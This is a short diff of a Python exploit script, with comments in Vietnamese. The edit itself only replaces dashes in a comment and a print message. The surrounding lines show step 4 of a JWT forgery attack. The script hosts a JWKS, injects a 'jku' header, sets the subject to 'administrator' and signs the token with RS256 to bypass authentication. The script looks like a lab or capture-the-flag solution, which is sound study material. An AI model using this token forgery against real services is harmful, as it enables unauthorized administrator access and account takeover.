@@ -205,7 +205,7 @@ def main():
     print(f"[+] JWKS hosted: {jku_url}")
     print(f"[+] kid         : {kid}")
 
-    # STEP 4: Dựng JWT giả — thêm jku vào header, đổi sub, ký RS256
+    # STEP 4: Dựng JWT giả - thêm jku vào header, đổi sub, ký RS256
     print("\n[*] STEP 4: Dựng JWT với jku injection + sub='administrator'")
     forged_header = {
         "kid": kid,
@@ -218,7 +218,7 @@ def main():
     forged_token = exploit_bot.sign_rs256(forged_header, forged_payload)
 
     if not exploit_bot.verify_rs256(forged_token):
-        print("[-] Tự verify thất bại — lỗi ký.")
+        print("[-] Tự verify thất bại - lỗi ký.")
         return
     print(f"[+] Token đã ký & verify OK: {forged_token[:100]}...")
 
